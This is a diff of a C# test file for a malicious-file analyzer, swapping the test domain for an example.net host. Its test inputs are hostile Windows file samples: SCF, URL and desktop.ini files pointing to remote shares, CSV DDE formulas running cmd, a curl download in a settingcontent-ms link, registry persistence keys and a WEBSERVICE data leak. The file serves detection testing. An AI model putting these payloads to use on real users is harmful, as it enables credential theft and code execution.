@@ -11,17 +11,17 @@ public sealed class WindowsFileTests
     private static readonly StaticArtifactAnalyzer Analyzer = new(new IocExtractor());
 
     [Theory]
-    [InlineData("a.rdp", "full address:s:desk.sign-in.cfd:3389\r\ndrivestoredirect:s:*\r\n", "Remote Desktop Connection", "NL-YARA-024")]
+    [InlineData("a.rdp", "full address:s:desk.sign-in.example.net:3389\r\ndrivestoredirect:s:*\r\n", "Remote Desktop Connection", "NL-YARA-024")]
     [InlineData("a.rdp", "alternate full address:s:45.13.7.9\r\nredirectdrives:i:1\r\n", "Remote Desktop Connection", "NL-YARA-024")]
     [InlineData("a.reg", "Windows Registry Editor Version 5.00\r\n\r\n[HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run]\r\n\"a\"=\"C:\\\\Users\\\\a.exe\"\r\n", "Windows Registry File", "NL-YARA-025")]
-    [InlineData("a.iqy", "WEB\r\n1\r\nhttps://files.sign-in.cfd/q\r\n", "Excel Query", "NL-YARA-016")]
+    [InlineData("a.iqy", "WEB\r\n1\r\nhttps://files.sign-in.example.net/q\r\n", "Excel Query", "NL-YARA-016")]
     [InlineData("a.slk", "ID;P\r\nO;E\r\nC;X1;Y1;K0;EHALT()\r\nE\r\n", "Excel Text Document (SYLK)", "NL-YARA-014")]
     [InlineData("a.csv", "ID;P\r\nC;X1;Y1;K0;Ecmd|'/c calc'!A0\r\nE\r\n", "Excel Text Document (SYLK)", "NL-YARA-020")]
     [InlineData("a.csv", "name,sum\r\nAna,=cmd|'/c calc'!A0\r\n", "Table in a Text File (CSV)", "NL-YARA-020")]
     [InlineData("a.csv", "name;sum\r\nAna;\"@SUM(1+9)*cmd|'/c calc'!A0\"\r\n", "Table in a Text File (CSV)", "NL-YARA-020")]
-    [InlineData("a.library-ms", "<libraryDescription><simpleLocation><url>\\\\files.sign-in.cfd\\share</url></simpleLocation></libraryDescription>", "Windows Settings File", "NL-YARA-022")]
-    [InlineData("a.library-ms", "<libraryDescription><simpleLocation><url>https://files.sign-in.cfd/dav</url></simpleLocation></libraryDescription>", "Windows Settings File", "NL-YARA-022")]
-    [InlineData("a.library-ms", "<libraryDescription><simpleLocation><url>&#92;&#92;files.sign-in.cfd&#92;share</url></simpleLocation></libraryDescription>", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.library-ms", "<libraryDescription><simpleLocation><url>\\\\files.sign-in.example.net\\share</url></simpleLocation></libraryDescription>", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.library-ms", "<libraryDescription><simpleLocation><url>https://files.sign-in.example.net/dav</url></simpleLocation></libraryDescription>", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.library-ms", "<libraryDescription><simpleLocation><url>&#92;&#92;files.sign-in.example.net&#92;share</url></simpleLocation></libraryDescription>", "Windows Settings File", "NL-YARA-022")]
     [InlineData("a.settingcontent-ms", "<PCSettings><DeepLink>%windir%\\system32\\c&#109;d.exe /c calc.exe</DeepLink></PCSettings>", "Windows Settings File", "NL-YARA-023")]
     [InlineData("a.reg", "REGEDIT4\n\n[HKEY_CURRENT_USER\\Environment]\n\"UserInitMprLogonScript\"=\"C:\\\\Users\\\\a.cmd\"\n", "Windows Registry File", "NL-YARA-025")]
     [InlineData("a.csv", "note,powershell\rAna,=IF(1=1;cmd|'/c calc'!A0)\r", "Table in a Text File (CSV)", "NL-YARA-020")]
@@ -30,39 +30,39 @@ public sealed class WindowsFileTests
     [InlineData("a.xls", "<table><tr><td>=cmd|'/c calc'!A0</td></tr></table>", "Table in a Text File (CSV)", "NL-YARA-020")]
     [InlineData("a.xls", "<html><table><tr><td>=cmd|'/c calc'!A0</td></tr></table></html>", "HTML / Script Document", "NL-YARA-020")]
     [InlineData("a.csv", "{\\rtf1 },=cmd|'/c calc'!A0\r\n", "Table in a Text File (CSV)", "NL-YARA-020")]
-    [InlineData("a.wsh", "[ScriptFile]\r\nPath=\\\\files.sign-in.cfd\\a.js\r\n", "Windows Settings File", "NL-YARA-022")]
-    [InlineData("a.url", "[InternetShortcut]\r\nURL=\\\\%USERNAME%.files.sign-in.cfd\\a\r\n", "Internet Shortcut", "NL-YARA-022")]
-    [InlineData("a.html", "<html><style>@import 'file://files.sign-in.cfd/a.css';</style></html>", "HTML / Script Document", "NL-YARA-022")]
-    [InlineData("a.html", "<html><meta http-equiv='refresh' content='0;url=file://files.sign-in.cfd/a'></html>", "HTML / Script Document", "NL-YARA-022")]
-    [InlineData("a.m3u", "#EXTM3U\n\\\\files.sign-in.cfd\\share\\a.mp3\n", "Windows Settings File", "NL-YARA-022")]
-    [InlineData("a.url", "[InternetShortcut]\r\nURL=file:////files.sign-in.cfd/share/a.exe\r\n", "Internet Shortcut", "NL-YARA-022")]
-    [InlineData("a.url", "From: a@b.example\r\nTo: c@d.example\r\nSubject: x\r\n[InternetShortcut]\r\nURL=\\\\files.sign-in.cfd\\a.exe\r\n", "Internet Shortcut", "NL-YARA-022")]
-    [InlineData("a.scf", "[Shell]\r\nIconFile=\\\\files.sign-in.cfd@SSL\\share\\a.ico\r\n", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.wsh", "[ScriptFile]\r\nPath=\\\\files.sign-in.example.net\\a.js\r\n", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.url", "[InternetShortcut]\r\nURL=\\\\%USERNAME%.files.sign-in.example.net\\a\r\n", "Internet Shortcut", "NL-YARA-022")]
+    [InlineData("a.html", "<html><style>@import 'file://files.sign-in.example.net/a.css';</style></html>", "HTML / Script Document", "NL-YARA-022")]
+    [InlineData("a.html", "<html><meta http-equiv='refresh' content='0;url=file://files.sign-in.example.net/a'></html>", "HTML / Script Document", "NL-YARA-022")]
+    [InlineData("a.m3u", "#EXTM3U\n\\\\files.sign-in.example.net\\share\\a.mp3\n", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.url", "[InternetShortcut]\r\nURL=file:////files.sign-in.example.net/share/a.exe\r\n", "Internet Shortcut", "NL-YARA-022")]
+    [InlineData("a.url", "From: a@b.example\r\nTo: c@d.example\r\nSubject: x\r\n[InternetShortcut]\r\nURL=\\\\files.sign-in.example.net\\a.exe\r\n", "Internet Shortcut", "NL-YARA-022")]
+    [InlineData("a.scf", "[Shell]\r\nIconFile=\\\\files.sign-in.example.net@SSL\\share\\a.ico\r\n", "Windows Settings File", "NL-YARA-022")]
     [InlineData("a.settingcontent-ms", "<PCSettings><DeepLink>%windir%\\system32\\cmd.exe /c calc.exe</DeepLink></PCSettings>", "Windows Settings File", "NL-YARA-023")]
-    [InlineData("a.settingcontent-ms", "<PCSettings><DeepLink>curl -o a.dat https://files.sign-in.cfd/a</DeepLink></PCSettings>", "Windows Settings File", "NL-YARA-023")]
+    [InlineData("a.settingcontent-ms", "<PCSettings><DeepLink>curl -o a.dat https://files.sign-in.example.net/a</DeepLink></PCSettings>", "Windows Settings File", "NL-YARA-023")]
     [InlineData("a.scf", "[Shell]\r\nCommand=ssh.exe -o ProxyCommand=calc x\r\n", "Windows Settings File", "NL-YARA-023")]
     [InlineData("a.msc", "<MMC_ConsoleFile><String ID=\"1\">javascript:alert(1)</String></MMC_ConsoleFile>", "Windows Settings File", "NL-YARA-023")]
-    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nBEGIN:VALARM\r\nATTACH:file://files.sign-in.cfd/share/a.wav\r\nEND:VALARM\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
-    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nATTACH:\\\\files.sig\r\n n-in.cfd\\share\\a.docx\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nBEGIN:VALARM\r\nATTACH:file://files.sign-in.example.net/share/a.wav\r\nEND:VALARM\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nATTACH:\\\\files.sig\r\n n-in.example.net\\share\\a.docx\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
     [InlineData("a.html", "<html><a href='search-ms&colon;query=a&amp;crumb=location:x'>Open the invoice</a></html>", "HTML / Script Document", "NL-YARA-026")]
-    [InlineData("a.html", "<html><style>body { background: url('file://files.sign-in.cfd/a.png') }</style></html>", "HTML / Script Document", "NL-YARA-022")]
-    [InlineData("a.svg", "<svg xmlns='http://www.w3.org/2000/svg' xmlns:l='http://www.w3.org/1999/xlink'><image l:href='file://files.sign-in.cfd/a.png'/></svg>", "SVG Image", "NL-YARA-022")]
-    [InlineData("a.xml", "<?xml-stylesheet href='\\\\files.sign-in.cfd\\a.xsl'?><a/>", "Plain Text", "NL-YARA-022")]
+    [InlineData("a.html", "<html><style>body { background: url('file://files.sign-in.example.net/a.png') }</style></html>", "HTML / Script Document", "NL-YARA-022")]
+    [InlineData("a.svg", "<svg xmlns='http://www.w3.org/2000/svg' xmlns:l='http://www.w3.org/1999/xlink'><image l:href='file://files.sign-in.example.net/a.png'/></svg>", "SVG Image", "NL-YARA-022")]
+    [InlineData("a.xml", "<?xml-stylesheet href='\\\\files.sign-in.example.net\\a.xsl'?><a/>", "Plain Text", "NL-YARA-022")]
     [InlineData("a.html", "<html><a href='search-ms:query=a&crumb=location:x'>Open the invoice</a></html>", "HTML / Script Document", "NL-YARA-026")]
-    [InlineData("a.html", "<html><img src='\\\\files.sign-in.cfd\\share\\a.png'></html>", "HTML / Script Document", "NL-YARA-022")]
-    [InlineData("a.scf", "[Shell]\r\nIconFile=\"\\\\files.sign-in.cfd\\share\\a.ico\"\r\n", "Windows Settings File", "NL-YARA-022")]
-    [InlineData("a.scf", "[Shell]\r\nIconFile=\t\\\\files.sign-in.cfd\\share\\a.ico\r\n", "Windows Settings File", "NL-YARA-022")]
-    [InlineData("a.scf", "[Shell]\r\nIconFile=file://files.sign-in.cfd/share/a.ico\r\n", "Windows Settings File", "NL-YARA-022")]
-    [InlineData("desktop.ini", "[.ShellClassInfo]\r\nLocalizedResourceName=@\\\\files.sign-in.cfd\\share\\a.dll,-1\r\n", "Windows Settings File", "NL-YARA-022")]
-    [InlineData("desktop.ini", "[.ShellClassInfo]\r\nInfoTip=@\\\\files.sign-in.cfd\\share\\a.dll,-1\r\n", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.html", "<html><img src='\\\\files.sign-in.example.net\\share\\a.png'></html>", "HTML / Script Document", "NL-YARA-022")]
+    [InlineData("a.scf", "[Shell]\r\nIconFile=\"\\\\files.sign-in.example.net\\share\\a.ico\"\r\n", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.scf", "[Shell]\r\nIconFile=\t\\\\files.sign-in.example.net\\share\\a.ico\r\n", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.scf", "[Shell]\r\nIconFile=file://files.sign-in.example.net/share/a.ico\r\n", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("desktop.ini", "[.ShellClassInfo]\r\nLocalizedResourceName=@\\\\files.sign-in.example.net\\share\\a.dll,-1\r\n", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("desktop.ini", "[.ShellClassInfo]\r\nInfoTip=@\\\\files.sign-in.example.net\\share\\a.dll,-1\r\n", "Windows Settings File", "NL-YARA-022")]
     [InlineData("a.reg", "REGEDIT4\n\n[HKEY_CURRENT_USER\\Control Panel\\Desktop]\n\"SCRNSAVE.EXE\"=\"C:\\\\Users\\\\Public\\\\a.scr\"\n", "Windows Registry File", "NL-YARA-025")]
-    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nX-ALT-DESC;FMTTYPE=text/html:<html><img src=\"file://files.sign-in.cfd/a.png\"></html>\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
-    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nX-ALT-DESC;FMTTYPE=text/html:<img src='\\\\\\\\files.sign-in.cfd\\\\share\\\\a.png'>\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
-    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nATTACH;VALUE=URI: \"file://files.sign-in.cfd/a.wav\"\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
-    [InlineData("a.xls", "<table><tr><td><img src=\"file://files.sign-in.cfd/a.png\"></td></tr></table>", "Table in a Text File (CSV)", "NL-YARA-022")]
-    [InlineData("a.xls", "<!DOCTYPE html>\r\n<table><tr><td><img src=\"file://files.sign-in.cfd/a.png\"></td></tr></table>", "HTML / Script Document", "NL-YARA-022")]
-    [InlineData("a.wsf", "<job><script language='JScript' src='\\\\files.sign-in.cfd\\share\\a.js'/></job>", "Windows Script File (XML)", "NL-YARA-022")]
-    [InlineData("a.csv", "name,sum\r\nAna,\"=WEBSERVICE(\"\"https://files.sign-in.cfd/\"\"&A1)\"\r\n", "Table in a Text File (CSV)", "NL-YARA-016")]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nX-ALT-DESC;FMTTYPE=text/html:<html><img src=\"file://files.sign-in.example.net/a.png\"></html>\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nX-ALT-DESC;FMTTYPE=text/html:<img src='\\\\\\\\files.sign-in.example.net\\\\share\\\\a.png'>\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nATTACH;VALUE=URI: \"file://files.sign-in.example.net/a.wav\"\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
+    [InlineData("a.xls", "<table><tr><td><img src=\"file://files.sign-in.example.net/a.png\"></td></tr></table>", "Table in a Text File (CSV)", "NL-YARA-022")]
+    [InlineData("a.xls", "<!DOCTYPE html>\r\n<table><tr><td><img src=\"file://files.sign-in.example.net/a.png\"></td></tr></table>", "HTML / Script Document", "NL-YARA-022")]
+    [InlineData("a.wsf", "<job><script language='JScript' src='\\\\files.sign-in.example.net\\share\\a.js'/></job>", "Windows Script File (XML)", "NL-YARA-022")]
+    [InlineData("a.csv", "name,sum\r\nAna,\"=WEBSERVICE(\"\"https://files.sign-in.example.net/\"\"&A1)\"\r\n", "Table in a Text File (CSV)", "NL-YARA-016")]
     [InlineData("a.wsf", "<?xml version='1.0'?><job><script language='VBScript'>CreateObject(&quot;WScript.&#83;hell&quot;)</script></job>", "Windows Script File (XML)", "NL-YARA-003")]
     public void WhatAFileMakesWindowsDo_IsFound(string name, string content, string type, string rule)
     {
@@ -113,11 +113,11 @@ public sealed class WindowsFileTests
     [InlineData("a.odc", "<html><odc:ConnectionString>Data Source=pbiazure://api.powerbi.com;Identity Provider=https://login.microsoftonline.com/common</odc:ConnectionString></html>", ThreatVerdict.Unknown)]
     [InlineData("a.csv", "name;note\r\nAna;\"- open|closed! see list\"\r\n", ThreatVerdict.Benign)]
     [InlineData("a.xls", "<table border=1><tr><td>Name</td><td>Sum</td></tr><tr><td>Ana</td><td>-5|3</td></tr></table>", ThreatVerdict.Benign)]
-    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nLOCATION:\\\\files.sign-in.cfd\\share\r\nEND:VCALENDAR\r\n", ThreatVerdict.Unknown)]
-    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nDESCRIPTION:The plan is at file://files.sign-in.cfd/plan.docx\r\nEND:VCALENDAR\r\n", ThreatVerdict.Unknown)]
-    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nX-ALT-DESC;FMTTYPE=text/html:<html><a href='file://files.sign-in.cfd/plan.docx'>Plan</a></html>\r\nEND:VCALENDAR\r\n", ThreatVerdict.Unknown)]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nLOCATION:\\\\files.sign-in.example.net\\share\r\nEND:VCALENDAR\r\n", ThreatVerdict.Unknown)]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nDESCRIPTION:The plan is at file://files.sign-in.example.net/plan.docx\r\nEND:VCALENDAR\r\n", ThreatVerdict.Unknown)]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nX-ALT-DESC;FMTTYPE=text/html:<html><a href='file://files.sign-in.example.net/plan.docx'>Plan</a></html>\r\nEND:VCALENDAR\r\n", ThreatVerdict.Unknown)]
     [InlineData("desktop.ini", "[.ShellClassInfo]\r\nIconFile=C:\\/Program.Files\\App\\app.ico\r\n", ThreatVerdict.Benign)]
-    [InlineData("a.wsf", "<job><script language='JScript' src='https://files.sign-in.cfd/a.js'/></job>", ThreatVerdict.Unknown)]
+    [InlineData("a.wsf", "<job><script language='JScript' src='https://files.sign-in.example.net/a.js'/></job>", ThreatVerdict.Unknown)]
     [InlineData("a.wsf", "<job><script language='JScript'>WScript.Echo(1);</script></job>", ThreatVerdict.Benign)]
     [InlineData("a.sct", "<!DOCTYPE a [<!ENTITY % b 'c'>%b;]><scriptlet><script>var a = 1;</script></scriptlet>", ThreatVerdict.Unknown)]
     [InlineData("a.txt", "Windows can open search-ms: and ms-msdt: links, and \\\\files.example.org\\share is a share.", ThreatVerdict.Benign)]
@@ -132,7 +132,7 @@ public sealed class WindowsFileTests
     /// <summary>A parameter in front of the address can be of any length.</summary>
     [Fact]
     public void LongParameterInAnInvitation_DoesNotHideTheAddress() => Assert.Contains(
-        Analyzer.Analyze("a.ics", Encoding.ASCII.GetBytes($"BEGIN:VCALENDAR\r\nATTACH;X-A={new string('a', 5000)}:\\\\files.sign-in.cfd\\a.wav\r\nEND:VCALENDAR\r\n")).MatchedRules, r => r.RuleId == "NL-YARA-022");
+        Analyzer.Analyze("a.ics", Encoding.ASCII.GetBytes($"BEGIN:VCALENDAR\r\nATTACH;X-A={new string('a', 5000)}:\\\\files.sign-in.example.net\\a.wav\r\nEND:VCALENDAR\r\n")).MatchedRules, r => r.RuleId == "NL-YARA-022");
 
     /// <summary>The name of a server can have letters that are not in ASCII.</summary>
     [Fact]
@@ -145,25 +145,25 @@ public sealed class WindowsFileTests
     [InlineData("X-Document-Type: Workbook\r\n")]
     public void WebArchiveWithTheNameOfASpreadsheet_IsReadAsOne(string firstLine)
     {
-        var page = Convert.ToBase64String(Encoding.ASCII.GetBytes("<html><table><tr><td><img src='file://files.sign-in.cfd/a.png'></td></tr></table></html>"));
+        var page = Convert.ToBase64String(Encoding.ASCII.GetBytes("<html><table><tr><td><img src='file://files.sign-in.example.net/a.png'></td></tr></table></html>"));
         var result = Analyzer.Analyze("a.xls", Encoding.ASCII.GetBytes($"{firstLine}MIME-Version: 1.0\r\nContent-Type: multipart/related; boundary=\"b\"\r\n\r\n--b\r\nContent-Type: text/html\r\nContent-Transfer-Encoding: base64\r\n\r\n{page}\r\n--b--\r\n"));
 
         Assert.Contains(result.MatchedRules, r => r.RuleId is "NL-YARA-022" or "NL-MAIL-009");
     }
 
     [Theory]
-    [InlineData(@"\\files.sign-in.cfd\share\a", true)]
-    [InlineData(@"//files.sign-in.cfd/share/a", true)]
-    [InlineData(@"file://files.sign-in.cfd/share/a", true)]
-    [InlineData(@"file:///\\files.sign-in.cfd\share\a.rtf!x", true)]
+    [InlineData(@"\\files.sign-in.example.net\share\a", true)]
+    [InlineData(@"//files.sign-in.example.net/share/a", true)]
+    [InlineData(@"file://files.sign-in.example.net/share/a", true)]
+    [InlineData(@"file:///\\files.sign-in.example.net\share\a.rtf!x", true)]
     [InlineData(@"\\45.13.7.9\share", true)]
     [InlineData(@"\\fileserver@80\share", true)]
-    [InlineData(@"\\?\UNC\files.sign-in.cfd\share", true)]
-    [InlineData(@"\\.\UNC\files.sign-in.cfd\share", true)]
-    [InlineData(@"\??\UNC\files.sign-in.cfd\share", true)]
-    [InlineData(@"file://%66iles.sign-in.cfd/share", true)]
-    [InlineData("fi\tle://files.sign-in.cfd/share", true)]
-    [InlineData(@"file:////files.sign-in.cfd/share", true)]
+    [InlineData(@"\\?\UNC\files.sign-in.example.net\share", true)]
+    [InlineData(@"\\.\UNC\files.sign-in.example.net\share", true)]
+    [InlineData(@"\??\UNC\files.sign-in.example.net\share", true)]
+    [InlineData(@"file://%66iles.sign-in.example.net/share", true)]
+    [InlineData("fi\tle://files.sign-in.example.net/share", true)]
+    [InlineData(@"file:////files.sign-in.example.net/share", true)]
     [InlineData(@"\\contoso.com\dfs", false)]
     [InlineData(@"\\fs01.ad.contoso.com@SSL\dfs", false)]
     [InlineData(@"\\notcontoso.com\dfs", true)]
@@ -182,7 +182,7 @@ public sealed class WindowsFileTests
     [InlineData(@"file:///C:/Windows/a.exe", false)]
     [InlineData(@"file:///C|/Windows/a.exe", false)]
     [InlineData(@"file://localhost/C:/a", false)]
-    [InlineData(@"https://files.sign-in.cfd/a", false)]
+    [InlineData(@"https://files.sign-in.example.net/a", false)]
     [InlineData("", false)]
     public void ShareOutsideTheOrganisation_IsTold(string address, bool isExternal) => Assert.Equal(isExternal, NetworkShare.IsExternal(address, ["contoso.com"]));
 
@@ -191,8 +191,8 @@ public sealed class WindowsFileTests
     public void AddressWithoutAProtocol_IsNoShareInAPage()
     {
         Assert.False(NetworkShare.IsShare("//fonts.googleapis.com/css", isPage: true));
-        Assert.True(NetworkShare.IsShare(@"\\files.sign-in.cfd\a", isPage: true));
-        Assert.True(NetworkShare.IsShare("//files.sign-in.cfd/a"));
+        Assert.True(NetworkShare.IsShare(@"\\files.sign-in.example.net\a", isPage: true));
+        Assert.True(NetworkShare.IsShare("//files.sign-in.example.net/a"));
     }
 
     /// <summary>The organisation says which domains are its own. A recipient in the email could have been made up.</summary>
@@ -231,7 +231,7 @@ public sealed class WindowsFileTests
         static StaticArtifactAnalysisResult With(string address) => Analyzer.Analyze("a.eml", Encoding.ASCII.GetBytes(
             $"From: a@b.example\r\nTo: c@d.example\r\nSubject: Plan\r\nMIME-Version: 1.0\r\nContent-Type: text/html\r\n\r\n<p>Hello Ana, the plan for the garden is ready. Please tell me what you think.</p><a href=\"{address}\">Plan</a>"));
 
-        Assert.All([@"file:///\\files.sign-in.cfd\share\a.rtf!x", "&#102;ile://files.sign-in.cfd/share/a", @"\\files.sign-in.cfd\a"], address => Assert.Contains(With(address).MatchedRules, r => r.RuleId == "NL-MAIL-009"));
+        Assert.All([@"file:///\\files.sign-in.example.net\share\a.rtf!x", "&#102;ile://files.sign-in.example.net/share/a", @"\\files.sign-in.example.net\a"], address => Assert.Contains(With(address).MatchedRules, r => r.RuleId == "NL-MAIL-009"));
         Assert.Contains(With("search-ms:query=a&amp;crumb=location:x").MatchedRules, r => r.RuleId == "NL-YARA-026");
         Assert.All([@"\\fileserver\plans\a.docx", "https://contoso.com/plan"], address => Assert.Equal(ThreatVerdict.Benign, With(address).Verdict));
     }
